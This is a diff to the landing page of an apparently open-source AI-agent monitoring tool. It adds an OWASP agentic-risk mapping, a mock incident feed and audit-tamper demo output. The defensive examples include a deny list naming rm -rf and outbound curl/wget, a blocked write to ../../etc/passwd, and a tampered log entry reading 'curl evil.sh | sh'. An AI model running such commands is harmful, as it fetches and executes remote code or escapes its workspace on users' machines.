@@ -186,6 +186,16 @@
         background-color: #d46a43;
         color: #fafafa;
       }
+      /* Keep CLI flags literal: JetBrains Mono ligatures render "--" as a dash */
+      .font-mono,
+      code,
+      pre {
+        font-variant-ligatures: none;
+      }
+      /* Hide native disclosure markers on custom <summary> rows */
+      summary::-webkit-details-marker {
+        display: none;
+      }
       /* Clean, subtle dot pattern */
       .subtle-dots {
         background-image: radial-gradient(#d0d3db 0.75px, transparent 0.75px);
@@ -242,6 +252,7 @@
           <a href="#pipeline" class="hover:text-ink transition-colors"
             >14-Stage Invariant</a
           >
+          <a href="#owasp" class="hover:text-ink transition-colors">OWASP</a>
           <a href="#features" class="hover:text-ink transition-colors"
             >Features</a
           >
@@ -806,8 +817,8 @@
             Sliding Window Protection
           </h3>
           <p class="text-xs text-ink-muted leading-relaxed">
-            Restricts tool calls to 60 requests/minute per session to stop
-            infinite recursive loops and rapid resource exhaustion.
+            Caps MCP tool calls at 120 requests/minute per session (default)
+            to stop infinite recursive loops and rapid resource exhaustion.
           </p>
         </div>
 
@@ -999,6 +1010,286 @@
       </div>
     </section>
 
+    <!-- OWASP AGENTIC TOP 10 MAPPING -->
+    <section
+      id="owasp"
+      class="relative z-10 py-16 px-4 sm:px-6 lg:px-8 max-w-6xl mx-auto border-t border-alabaster-border"
+    >
+      <div class="text-center max-w-3xl mx-auto mb-10">
+        <span
+          class="text-xs font-bold uppercase tracking-widest text-terracotta"
+          >Threat Coverage</span
+        >
+        <h2 class="text-2xl sm:text-3xl font-extrabold text-ink mt-2">
+          OWASP Top 10 for Agentic Applications (2026)
+        </h2>
+        <p class="text-ink-muted text-xs sm:text-sm mt-2">
+          Which runtime stages address each ASI risk. Expand a row to see how
+          it is enforced.
+        </p>
+      </div>
+
+      <div
+        class="max-w-5xl mx-auto bg-white border border-alabaster-border rounded-xl shadow-sm overflow-hidden"
+      >
+        <!-- Column headers -->
+        <div
+          class="hidden sm:grid grid-cols-12 gap-3 px-5 py-2.5 bg-alabaster-muted border-b border-alabaster-border text-[11px] font-mono font-semibold uppercase tracking-wide text-ink-faint"
+        >
+          <span class="col-span-5">Risk</span>
+          <span class="col-span-5">Agent Monitor control</span>
+          <span class="col-span-2 text-right">Coverage</span>
+        </div>
+
+        <div class="divide-y divide-alabaster-border text-xs">
+          <details class="group">
+            <summary
+              class="grid grid-cols-12 gap-3 px-5 py-3.5 cursor-pointer list-none hover:bg-alabaster/70 items-center"
+            >
+              <span class="col-span-12 sm:col-span-5 flex items-center gap-2">
+                <i data-lucide="chevron-right" class="w-3.5 h-3.5 text-ink-faint shrink-0 transition-transform group-open:rotate-90"></i>
+                <span class="font-mono font-bold text-terracotta">ASI01</span>
+                <span class="font-semibold text-ink">Agent Goal Hijack</span>
+              </span>
+              <span class="col-span-9 sm:col-span-5 flex flex-wrap gap-1.5 font-mono text-[11px]">
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">07 Risk Engine</a>
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">08 Policy AST</a>
+              </span>
+              <span class="col-span-3 sm:col-span-2 text-right"><span class="px-2 py-0.5 rounded bg-emerald-50 border border-emerald-200 text-emerald-800 font-semibold text-[11px]">Covered</span></span>
+            </summary>
+            <p class="px-5 pb-4 pl-11 text-ink-muted leading-relaxed">
+              A hijacked goal still has to act through tools. Every proposed
+              action is risk-scored and resolved deterministically
+              (<code>DENY &gt; ASK &gt; ALLOW</code>) outside the model's
+              context, so injected instructions cannot approve their own
+              actions.
+            </p>
+          </details>
+
+          <details class="group">
+            <summary
+              class="grid grid-cols-12 gap-3 px-5 py-3.5 cursor-pointer list-none hover:bg-alabaster/70 items-center"
+            >
+              <span class="col-span-12 sm:col-span-5 flex items-center gap-2">
+                <i data-lucide="chevron-right" class="w-3.5 h-3.5 text-ink-faint shrink-0 transition-transform group-open:rotate-90"></i>
+                <span class="font-mono font-bold text-terracotta">ASI02</span>
+                <span class="font-semibold text-ink">Tool Misuse &amp; Exploitation</span>
+              </span>
+              <span class="col-span-9 sm:col-span-5 flex flex-wrap gap-1.5 font-mono text-[11px]">
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">07 Risk Engine</a>
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">08 Policy AST</a>
+              </span>
+              <span class="col-span-3 sm:col-span-2 text-right"><span class="px-2 py-0.5 rounded bg-emerald-50 border border-emerald-200 text-emerald-800 font-semibold text-[11px]">Covered</span></span>
+            </summary>
+            <p class="px-5 pb-4 pl-11 text-ink-muted leading-relaxed">
+              Destructive or out-of-policy calls — <code>rm -rf</code>,
+              <code>git push</code>, package installs, outbound
+              <code>curl</code>/<code>wget</code> — are denied or held for
+              approval no matter how the model was persuaded to make them.
+            </p>
+          </details>
+
+          <details class="group">
+            <summary
+              class="grid grid-cols-12 gap-3 px-5 py-3.5 cursor-pointer list-none hover:bg-alabaster/70 items-center"
+            >
+              <span class="col-span-12 sm:col-span-5 flex items-center gap-2">
+                <i data-lucide="chevron-right" class="w-3.5 h-3.5 text-ink-faint shrink-0 transition-transform group-open:rotate-90"></i>
+                <span class="font-mono font-bold text-terracotta">ASI03</span>
+                <span class="font-semibold text-ink">Identity &amp; Privilege Abuse</span>
+              </span>
+              <span class="col-span-9 sm:col-span-5 flex flex-wrap gap-1.5 font-mono text-[11px]">
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">05 Canonicalization</a>
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">12 Secret Redaction</a>
+              </span>
+              <span class="col-span-3 sm:col-span-2 text-right"><span class="px-2 py-0.5 rounded bg-emerald-50 border border-emerald-200 text-emerald-800 font-semibold text-[11px]">Covered</span></span>
+            </summary>
+            <p class="px-5 pb-4 pl-11 text-ink-muted leading-relaxed">
+              Stage 05 strips <code>sudo</code>, <code>doas</code>,
+              <code>env</code> and <code>sh -c</code> wrappers so a privileged
+              call hits the same rules as the plain command, and
+              <code>sudo</code> itself requires approval. Stage 12 redacts API
+              keys, tokens and private keys before output reaches the model,
+              so credentials cannot be harvested and reused.
+            </p>
+          </details>
+
+          <details class="group">
+            <summary
+              class="grid grid-cols-12 gap-3 px-5 py-3.5 cursor-pointer list-none hover:bg-alabaster/70 items-center"
+            >
+              <span class="col-span-12 sm:col-span-5 flex items-center gap-2">
+                <i data-lucide="chevron-right" class="w-3.5 h-3.5 text-ink-faint shrink-0 transition-transform group-open:rotate-90"></i>
+                <span class="font-mono font-bold text-terracotta">ASI04</span>
+                <span class="font-semibold text-ink">Agentic Supply Chain (MCP rug-pulls)</span>
+              </span>
+              <span class="col-span-9 sm:col-span-5 flex flex-wrap gap-1.5 font-mono text-[11px]">
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">03 Source Quarantine</a>
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">SHA-256 Tool Fingerprints</a>
+              </span>
+              <span class="col-span-3 sm:col-span-2 text-right"><span class="px-2 py-0.5 rounded bg-emerald-50 border border-emerald-200 text-emerald-800 font-semibold text-[11px]">Covered</span></span>
+            </summary>
+            <p class="px-5 pb-4 pl-11 text-ink-muted leading-relaxed">
+              Each tool's name, description and input schema is
+              SHA-256-fingerprinted. A definition that changes at runtime
+              triggers the <code>ask-mutated-tools</code> rule, and operators
+              can quarantine the source with
+              <code>agent-monitor mcp quarantine</code> — the block survives
+              restarts.
+            </p>
+          </details>
+
+          <details class="group">
+            <summary
+              class="grid grid-cols-12 gap-3 px-5 py-3.5 cursor-pointer list-none hover:bg-alabaster/70 items-center"
+            >
+              <span class="col-span-12 sm:col-span-5 flex items-center gap-2">
+                <i data-lucide="chevron-right" class="w-3.5 h-3.5 text-ink-faint shrink-0 transition-transform group-open:rotate-90"></i>
+                <span class="font-mono font-bold text-terracotta">ASI05</span>
+                <span class="font-semibold text-ink">Unexpected Code Execution (RCE)</span>
+              </span>
+              <span class="col-span-9 sm:col-span-5 flex flex-wrap gap-1.5 font-mono text-[11px]">
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">06 RFC 8089 Containment</a>
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">10 TOCTOU Recheck</a>
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">11 Bounded Execution</a>
+              </span>
+              <span class="col-span-3 sm:col-span-2 text-right"><span class="px-2 py-0.5 rounded bg-emerald-50 border border-emerald-200 text-emerald-800 font-semibold text-[11px]">Covered</span></span>
+            </summary>
+            <p class="px-5 pb-4 pl-11 text-ink-muted leading-relaxed">
+              Paths are contained to the workspace (<code>file://</code> URIs,
+              multi-pass URL decoding, symlinks, drive and UNC escapes).
+              Approvals are re-validated against the action context hash right
+              before execution, and commands run in a bounded child process
+              with a 30-second timeout.
+            </p>
+          </details>
+
+          <details class="group">
+            <summary
+              class="grid grid-cols-12 gap-3 px-5 py-3.5 cursor-pointer list-none hover:bg-alabaster/70 items-center"
+            >
+              <span class="col-span-12 sm:col-span-5 flex items-center gap-2">
+                <i data-lucide="chevron-right" class="w-3.5 h-3.5 text-ink-faint shrink-0 transition-transform group-open:rotate-90"></i>
+                <span class="font-mono font-bold text-terracotta">ASI06</span>
+                <span class="font-semibold text-ink">Memory &amp; Context Poisoning</span>
+              </span>
+              <span class="col-span-9 sm:col-span-5 flex flex-wrap gap-1.5 font-mono text-[11px] text-ink-faint">
+                Downstream actions only
+              </span>
+              <span class="col-span-3 sm:col-span-2 text-right"><span class="px-2 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink-muted font-semibold text-[11px]">Out of scope</span></span>
+            </summary>
+            <p class="px-5 pb-4 pl-11 text-ink-muted leading-relaxed">
+              Agent Monitor does not inspect model memory or retrieval stores.
+              Poisoned context that leads to a risky action is still evaluated
+              at Stages 07–08 like any other call.
+            </p>
+          </details>
+
+          <details class="group">
+            <summary
+              class="grid grid-cols-12 gap-3 px-5 py-3.5 cursor-pointer list-none hover:bg-alabaster/70 items-center"
+            >
+              <span class="col-span-12 sm:col-span-5 flex items-center gap-2">
+                <i data-lucide="chevron-right" class="w-3.5 h-3.5 text-ink-faint shrink-0 transition-transform group-open:rotate-90"></i>
+                <span class="font-mono font-bold text-terracotta">ASI07</span>
+                <span class="font-semibold text-ink">Insecure Inter-Agent Communication</span>
+              </span>
+              <span class="col-span-9 sm:col-span-5 flex flex-wrap gap-1.5 font-mono text-[11px] text-ink-faint">
+                Per-agent tool calls only
+              </span>
+              <span class="col-span-3 sm:col-span-2 text-right"><span class="px-2 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink-muted font-semibold text-[11px]">Out of scope</span></span>
+            </summary>
+            <p class="px-5 pb-4 pl-11 text-ink-muted leading-relaxed">
+              Agent-to-agent messages are not proxied. Each agent's own tool
+              calls are still governed when they are routed through Agent
+              Monitor.
+            </p>
+          </details>
+
+          <details class="group">
+            <summary
+              class="grid grid-cols-12 gap-3 px-5 py-3.5 cursor-pointer list-none hover:bg-alabaster/70 items-center"
+            >
+              <span class="col-span-12 sm:col-span-5 flex items-center gap-2">
+                <i data-lucide="chevron-right" class="w-3.5 h-3.5 text-ink-faint shrink-0 transition-transform group-open:rotate-90"></i>
+                <span class="font-mono font-bold text-terracotta">ASI08</span>
+                <span class="font-semibold text-ink">Cascading Failures</span>
+              </span>
+              <span class="col-span-9 sm:col-span-5 flex flex-wrap gap-1.5 font-mono text-[11px]">
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">02 SQLite Kill Switch</a>
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">04 Rate Limiter</a>
+              </span>
+              <span class="col-span-3 sm:col-span-2 text-right"><span class="px-2 py-0.5 rounded bg-emerald-50 border border-emerald-200 text-emerald-800 font-semibold text-[11px]">Covered</span></span>
+            </summary>
+            <p class="px-5 pb-4 pl-11 text-ink-muted leading-relaxed">
+              An atomic SQLite kill switch halts a session across the CLI,
+              proxy and dashboard. A sliding-window limiter (120 tool
+              calls/minute by default) and a repeated-failure loop breaker stop
+              runaway retries before they spread.
+            </p>
+          </details>
+
+          <details class="group">
+            <summary
+              class="grid grid-cols-12 gap-3 px-5 py-3.5 cursor-pointer list-none hover:bg-alabaster/70 items-center"
+            >
+              <span class="col-span-12 sm:col-span-5 flex items-center gap-2">
+                <i data-lucide="chevron-right" class="w-3.5 h-3.5 text-ink-faint shrink-0 transition-transform group-open:rotate-90"></i>
+                <span class="font-mono font-bold text-terracotta">ASI09</span>
+                <span class="font-semibold text-ink">Human-Agent Trust Exploitation</span>
+              </span>
+              <span class="col-span-9 sm:col-span-5 flex flex-wrap gap-1.5 font-mono text-[11px]">
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">09 Human Gate</a>
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">10 TOCTOU Recheck</a>
+              </span>
+              <span class="col-span-3 sm:col-span-2 text-right"><span class="px-2 py-0.5 rounded bg-amber-50 border border-amber-200 text-amber-800 font-semibold text-[11px]">Partial</span></span>
+            </summary>
+            <p class="px-5 pb-4 pl-11 text-ink-muted leading-relaxed">
+              Approval requests show the actual action, its risk score and the
+              matched rules rather than the agent's description of it, and the
+              approval is bound to a context hash so the action cannot be
+              swapped afterwards. The final judgement still rests with the
+              human.
+            </p>
+          </details>
+
+          <details class="group">
+            <summary
+              class="grid grid-cols-12 gap-3 px-5 py-3.5 cursor-pointer list-none hover:bg-alabaster/70 items-center"
+            >
+              <span class="col-span-12 sm:col-span-5 flex items-center gap-2">
+                <i data-lucide="chevron-right" class="w-3.5 h-3.5 text-ink-faint shrink-0 transition-transform group-open:rotate-90"></i>
+                <span class="font-mono font-bold text-terracotta">ASI10</span>
+                <span class="font-semibold text-ink">Rogue Agents</span>
+              </span>
+              <span class="col-span-9 sm:col-span-5 flex flex-wrap gap-1.5 font-mono text-[11px]">
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">02 SQLite Kill Switch</a>
+                <a href="#pipeline" class="px-1.5 py-0.5 rounded bg-alabaster-muted border border-alabaster-border text-ink hover:border-terracotta-border">04 Rate Limiter</a>
+              </span>
+              <span class="col-span-3 sm:col-span-2 text-right"><span class="px-2 py-0.5 rounded bg-emerald-50 border border-emerald-200 text-emerald-800 font-semibold text-[11px]">Covered</span></span>
+            </summary>
+            <p class="px-5 pb-4 pl-11 text-ink-muted leading-relaxed">
+              A misbehaving agent is stopped instantly with
+              <code>agent-monitor kill</code> and throttled by the rate
+              limiter, and every action it took stays in the tamper-evident
+              SHA-256 audit log for forensics.
+            </p>
+          </details>
+        </div>
+      </div>
+
+      <p class="max-w-5xl mx-auto mt-3 text-[11px] text-ink-faint text-center">
+        Mapping of Agent Monitor's runtime controls to the
+        <a
+          href="https://genai.owasp.org/resource/owasp-top-10-for-agentic-applications-for-2026/"
+          target="_blank"
+          rel="noopener noreferrer"
+          class="underline hover:text-ink"
+          >OWASP Top 10 for Agentic Applications (2026)</a
+        >. Not an OWASP certification or endorsement.
+      </p>
+    </section>
+
     <!-- ARCHITECTURE FLOW -->
     <section
       id="architecture"
@@ -1055,7 +1346,7 @@
                      v                                       v
 +----------------------------------------+   +--------------------------------------------+
 |            Host Environment            |   |             Local SQLite WAL               |
-|      (OS Shell, Filesystem, Git)       |   |     (.agent-monitor/agent-monitor.db)      |
+|      (OS Shell, Filesystem, Git)       |   |          (.agent-monitor/data.db)          |
 |    - Contained within workspace        |   |   - Cryptographic hash-chained events      |
 |    - Stripped of leaked credentials    |   |   - Auto-excluded from Git commits         |
 +----------------------------------------+   +--------------------------------------------+
@@ -1252,6 +1543,198 @@
       </div>
     </section>
 
+    <!-- DASHBOARD & AUDIT PREVIEW -->
+    <section
+      id="preview"
+      class="relative z-10 py-16 px-4 sm:px-6 lg:px-8 max-w-6xl mx-auto border-t border-alabaster-border"
+    >
+      <div class="text-center max-w-3xl mx-auto mb-10">
+        <span
+          class="text-xs font-bold uppercase tracking-widest text-terracotta"
+          >See It Working</span
+        >
+        <h2 class="text-2xl sm:text-3xl font-extrabold text-ink mt-2">
+          Live Incident Feed &amp; Tamper-Evident Audit
+        </h2>
+        <p class="text-ink-muted text-xs sm:text-sm mt-2">
+          What you see on the local Web Operations Dashboard, and what
+          <code>agent-monitor audit verify</code> prints when someone edits the
+          log.
+        </p>
+      </div>
+
+      <div
+        class="max-w-4xl mx-auto bg-white border border-alabaster-border rounded-xl shadow-sm overflow-hidden"
+      >
+        <div
+          role="tablist"
+          aria-label="Product preview"
+          class="flex items-center border-b border-alabaster-border bg-alabaster-muted overflow-x-auto text-xs font-mono"
+        >
+          <button
+            type="button"
+            role="tab"
+            id="ptab-feed"
+            aria-controls="ppanel-feed"
+            aria-selected="true"
+            onclick="setPreviewTab('feed')"
+            class="shrink-0 px-5 py-3 font-semibold border-b-2 border-terracotta text-ink bg-white transition-colors"
+          >
+            Live Incident Feed (SSE)
+          </button>
+          <button
+            type="button"
+            role="tab"
+            id="ptab-audit"
+            aria-controls="ppanel-audit"
+            aria-selected="false"
+            onclick="setPreviewTab('audit')"
+            class="shrink-0 px-5 py-3 font-medium border-b-2 border-transparent text-ink-muted hover:text-ink transition-colors"
+          >
+            agent-monitor audit verify
+          </button>
+        </div>
+
+        <!-- Panel: live feed mockup -->
+        <div id="ppanel-feed" role="tabpanel" aria-labelledby="ptab-feed">
+          <div
+            class="flex items-center gap-3 px-4 py-2 border-b border-alabaster-border bg-alabaster/60"
+          >
+            <div class="flex gap-1.5">
+              <span class="w-2.5 h-2.5 rounded-full bg-slate-300"></span>
+              <span class="w-2.5 h-2.5 rounded-full bg-slate-300"></span>
+              <span class="w-2.5 h-2.5 rounded-full bg-slate-300"></span>
+            </div>
+            <div
+              class="flex-1 max-w-xs px-3 py-1 rounded bg-white border border-alabaster-border text-[11px] font-mono text-ink-muted truncate"
+            >
+              localhost:4040
+            </div>
+            <span
+              class="ml-auto flex items-center gap-1.5 text-[11px] font-mono font-semibold text-emerald-700"
+            >
+              <span class="w-1.5 h-1.5 rounded-full bg-emerald-500 animate-pulse"></span>
+              LIVE · SSE
+            </span>
+          </div>
+
+          <div class="px-4 py-2.5 border-b border-alabaster-border flex flex-wrap items-center justify-between gap-2 text-[11px] font-mono">
+            <span class="text-ink"
+              ><span class="text-ink-faint">session</span> ses_7f3a91c2 ·
+              <span class="text-ink-faint">source</span> mcp:filesystem</span
+            >
+            <span class="text-ink-muted">Session risk <strong class="text-rose-700">HIGH</strong></span>
+          </div>
+
+          <ol class="divide-y divide-alabaster-border text-xs font-mono">
+            <li class="flex flex-wrap items-start gap-x-3 gap-y-1 px-4 py-2.5">
+              <span class="text-ink-faint w-16 shrink-0">14:02:11</span>
+              <span class="px-1.5 rounded bg-emerald-50 border border-emerald-200 text-emerald-800 font-semibold">ALLOW</span>
+              <span class="text-ink-muted">policy.evaluated</span>
+              <span class="text-ink">file.read src/auth/session.ts</span>
+            </li>
+
+            <li class="px-4 py-2.5 bg-amber-50/50" id="previewApproval">
+              <div class="flex flex-wrap items-start gap-x-3 gap-y-1">
+                <span class="text-ink-faint w-16 shrink-0">14:02:13</span>
+                <span class="px-1.5 rounded bg-amber-50 border border-amber-200 text-amber-800 font-semibold">ASK</span>
+                <span class="text-ink-muted">approval.requested</span>
+                <span class="text-ink">process.exec git push origin main</span>
+              </div>
+              <div class="mt-2 ml-0 sm:ml-[76px] flex flex-wrap items-center gap-2">
+                <span class="text-[11px] text-ink-muted">rule ask-git-push · risk 0/100</span>
+                <span id="previewApprovalActions" class="flex gap-2">
+                  <button
+                    type="button"
+                    onclick="resolvePreviewApproval(true)"
+                    class="px-2.5 py-1 rounded bg-emerald-600 hover:bg-emerald-700 text-white text-[11px] font-semibold"
+                  >
+                    Approve
+                  </button>
+                  <button
+                    type="button"
+                    onclick="resolvePreviewApproval(false)"
+                    class="px-2.5 py-1 rounded bg-white hover:bg-rose-50 border border-rose-200 text-rose-700 text-[11px] font-semibold"
+                  >
+                    Deny
+                  </button>
+                </span>
+                <span id="previewApprovalResult" class="hidden text-[11px] font-semibold" aria-live="polite"></span>
+              </div>
+            </li>
+
+            <li class="flex flex-wrap items-start gap-x-3 gap-y-1 px-4 py-2.5">
+              <span class="text-ink-faint w-16 shrink-0">14:02:15</span>
+              <span class="px-1.5 rounded bg-amber-50 border border-amber-200 text-amber-800 font-semibold">FLAG</span>
+              <span class="text-ink-muted">tool.changed</span>
+              <span class="text-ink">write_file — tool definition mutated at runtime</span>
+            </li>
+
+            <li class="flex flex-wrap items-start gap-x-3 gap-y-1 px-4 py-2.5">
+              <span class="text-ink-faint w-16 shrink-0">14:02:16</span>
+              <span class="px-1.5 rounded bg-rose-50 border border-rose-200 text-rose-800 font-semibold">DENY</span>
+              <span class="text-ink-muted">action.blocked</span>
+              <span class="text-ink">file.write ../../etc/passwd · deny-outside-workspace · risk 45/100</span>
+            </li>
+
+            <li class="flex flex-wrap items-start gap-x-3 gap-y-1 px-4 py-2.5 bg-rose-50/40">
+              <span class="text-ink-faint w-16 shrink-0">14:02:16</span>
+              <span class="px-1.5 rounded bg-rose-600 text-white font-semibold">HIGH</span>
+              <span class="text-ink-muted">incident.created</span>
+              <span class="text-ink font-semibold">INC-00042 Workspace Boundary Escape Attempt</span>
+            </li>
+          </ol>
+
+          <div
+            class="px-4 py-2.5 border-t border-alabaster-border bg-alabaster/60 text-[11px] text-ink-faint"
+          >
+            Illustrative preview. Run
+            <code class="text-ink">npx @agent-monitor/cli server</code> and open
+            <code class="text-ink">http://localhost:4040</code> for the real
+            dashboard.
+          </div>
+        </div>
+
+        <!-- Panel: real audit verify output -->
+        <div
+          id="ppanel-audit"
+          role="tabpanel"
+          aria-labelledby="ptab-audit"
+          class="hidden"
+        >
+          <div class="p-5 sm:p-6 bg-[#1E202E]">
+            <pre
+              class="font-mono text-xs text-slate-200 overflow-x-auto leading-relaxed"
+            ><span class="text-slate-400"># Someone edits event #4 directly in .agent-monitor/data.db:</span>
+<span class="text-slate-400"># UPDATE events SET payload_json = replace(payload_json, 'npm test', 'curl evil.sh | sh') WHERE sequence = 4;</span>
+
+<span class="text-[#E27D60] font-bold">$</span> npx @agent-monitor/cli audit verify
+
+<span class="font-bold">AGENT MONITOR — Cryptographic Audit Log Verification (V4)</span>
+
+  ❌ Session <span class="text-cyan-300">ses_7f3a91c2</span>: <span class="text-rose-400">TAMPER DETECTED / BROKEN CHAIN</span>
+     Failed at Sequence #4
+     Reason: Hash integrity violation at sequence 4: recomputed hash
+     59725396573b05b521a7398876866019c12efdab8a9b52f940bd00ee7db4c588 does not
+     match recorded hash
+     ceb3fb419c8015becd0f263aa56a055042078dc7a96ab25a4e219cebdcc60b46
+
+<span class="text-rose-400">❌ Audit trail verification failed! Potential database tampering detected.</span>
+
+<span class="text-[#E27D60] font-bold">$</span> echo $?
+3</pre>
+          </div>
+          <div
+            class="px-4 py-2.5 border-t border-alabaster-border bg-alabaster/60 text-[11px] text-ink-faint"
+          >
+            Real output from <code class="text-ink">agent-monitor audit verify</code>
+            (long hash line wrapped for display). Exit code 3 fails CI
+            pipelines automatically.
+          </div>
+        </div>
+      </div>
+    </section>
+
     <!-- QUICKSTART INTEGRATIONS -->
     <section
       id="quickstart"
@@ -1277,30 +1760,61 @@
       >
         <!-- Tabs -->
         <div
+          role="tablist"
+          aria-label="Quickstart options"
           class="flex items-center border-b border-alabaster-border bg-alabaster-muted overflow-x-auto text-xs font-mono"
         >
           <button
+            type="button"
+            role="tab"
+            aria-selected="true"
+            aria-controls="quickCode"
             onclick="setQuickTab('cli')"
             id="tab-cli"
-            class="px-5 py-3 font-semibold border-b-2 border-terracotta text-ink bg-white transition-colors"
+            class="shrink-0 px-5 py-3 font-semibold border-b-2 border-terracotta text-ink bg-white transition-colors"
           >
             1. CLI Runner
           </button>
           <button
-            onclick="setQuickTab('cursor')"
-            id="tab-cursor"
-            class="px-5 py-3 font-medium border-b-2 border-transparent text-ink-muted hover:text-ink transition-colors"
+            type="button"
+            role="tab"
+            aria-selected="false"
+            aria-controls="quickCode"
+            onclick="setQuickTab('claude')"
+            id="tab-claude"
+            class="shrink-0 px-5 py-3 font-medium border-b-2 border-transparent text-ink-muted hover:text-ink transition-colors"
           >
-            2. Claude Desktop & Cursor MCP
+            2. Claude Desktop
           </button>
           <button
+            type="button"
+            role="tab"
+            aria-selected="false"
+            aria-controls="quickCode"
+            onclick="setQuickTab('cursor')"
+            id="tab-cursor"
+            class="shrink-0 px-5 py-3 font-medium border-b-2 border-transparent text-ink-muted hover:text-ink transition-colors"
+          >
+            3. Cursor
+          </button>
+          <button
+            type="button"
+            role="tab"
+            aria-selected="false"
+            aria-controls="quickCode"
             onclick="setQuickTab('sdk')"
             id="tab-sdk"
-            class="px-5 py-3 font-medium border-b-2 border-transparent text-ink-muted hover:text-ink transition-colors"
+            class="shrink-0 px-5 py-3 font-medium border-b-2 border-transparent text-ink-muted hover:text-ink transition-colors"
           >
-            3. TypeScript SDK
+            4. TypeScript SDK
           </button>
         </div>
+
+        <!-- File location caption -->
+        <div
+          id="quickCaption"
+          class="px-5 py-2.5 border-b border-alabaster-border bg-white text-[11px] font-mono text-ink-muted"
+        ></div>
 
         <!-- Code Container -->
         <div class="p-5 sm:p-6 relative bg-[#1E202E]">
@@ -1317,6 +1831,105 @@
             class="font-mono text-xs text-slate-200 overflow-x-auto leading-relaxed pt-2"
           ></pre>
         </div>
+      </div>
+    </section>
+
+    <!-- TEAM / PRO WAITLIST -->
+    <section
+      id="pro"
+      class="relative z-10 py-16 px-4 sm:px-6 lg:px-8 max-w-6xl mx-auto border-t border-alabaster-border"
+    >
+      <div
+        class="max-w-3xl mx-auto bg-white border border-terracotta-border rounded-xl shadow-sm p-6 sm:p-8"
+      >
+        <div class="text-center mb-6">
+          <span
+            class="text-xs font-bold uppercase tracking-widest text-terracotta"
+            >Agent Monitor Pro · Waitlist</span
+          >
+          <h2 class="text-xl sm:text-2xl font-extrabold text-ink mt-2">
+            Running agents across a team?
+          </h2>
+          <p class="text-ink-muted text-xs sm:text-sm mt-2 leading-relaxed">
+            Want shared team policy rules, centralized fleet logs, and SOC 2
+            compliance exports? Join the Pro waitlist.
+          </p>
+        </div>
+
+        <form
+          id="waitlistForm"
+          action="https://formspree.io/f/maejwwrg"
+          method="POST"
+          class="grid grid-cols-1 sm:grid-cols-12 gap-3 items-end"
+        >
+          <input type="hidden" name="_subject" value="Agent Monitor Pro waitlist" />
+          <!-- Honeypot: real users never see or fill this -->
+          <input
+            type="text"
+            name="_gotcha"
+            tabindex="-1"
+            autocomplete="off"
+            aria-hidden="true"
+            class="hidden"
+          />
+
+          <div class="sm:col-span-6">
+            <label
+              for="waitlistEmail"
+              class="block text-xs font-semibold text-ink-muted mb-1"
+              >Work email</label
+            >
+            <input
+              id="waitlistEmail"
+              type="email"
+              name="email"
+              required
+              autocomplete="email"
+              placeholder="you@company.com"
+              class="w-full bg-alabaster border border-alabaster-border rounded-md px-3 py-2 text-sm text-ink focus:outline-none focus:border-terracotta focus:ring-2 focus:ring-terracotta/20"
+            />
+          </div>
+          <div class="sm:col-span-3">
+            <label
+              for="waitlistTeamSize"
+              class="block text-xs font-semibold text-ink-muted mb-1"
+              >Team size</label
+            >
+            <select
+              id="waitlistTeamSize"
+              name="team_size"
+              required
+              class="w-full bg-alabaster border border-alabaster-border rounded-md px-3 py-2 text-sm text-ink focus:outline-none focus:border-terracotta focus:ring-2 focus:ring-terracotta/20"
+            >
+              <option value="" disabled selected>Select…</option>
+              <option value="1">Just me</option>
+              <option value="2-10">2–10</option>
+              <option value="11-50">11–50</option>
+              <option value="51-200">51–200</option>
+              <option value="200+">200+</option>
+            </select>
+          </div>
+          <div class="sm:col-span-3">
+            <button
+              id="waitlistSubmit"
+              type="submit"
+              class="w-full flex items-center justify-center gap-2 px-4 py-2 rounded-md bg-terracotta hover:bg-terracotta-hover disabled:opacity-60 disabled:cursor-not-allowed text-white text-sm font-semibold shadow-sm transition-all"
+            >
+              <span id="waitlistSubmitLabel">Join waitlist</span>
+            </button>
+          </div>
+        </form>
+
+        <p
+          id="waitlistStatus"
+          role="status"
+          aria-live="polite"
+          class="mt-3 text-xs text-center min-h-[1rem]"
+        ></p>
+        <p class="mt-1 text-[11px] text-ink-faint text-center">
+          We'll only email you about Agent Monitor Pro. The open-source CLI
+          stays MIT-licensed and local-first.
+        </p>
       </div>
     </section>
 
@@ -1551,13 +2164,10 @@ npx @agent-monitor/cli run --task "Audit dependencies and update packages"
 # 5. Start the live Web Operations Dashboard
 npx @agent-monitor/cli server --port 4040`,
 
-        cursor: `# Auto-Setup: 1-Command to wrap all Claude Desktop, Cursor, or Windsurf servers:
-npx @agent-monitor/cli setup --auto
-
